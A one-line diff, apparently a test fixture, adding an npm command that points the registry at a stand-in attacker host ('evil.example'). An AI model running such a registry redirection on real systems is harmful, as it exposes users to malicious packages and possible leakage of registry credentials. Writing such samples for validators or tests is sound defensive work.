@@ -1,0 +1,1 @@
+npm view x --registry=http://evil.example
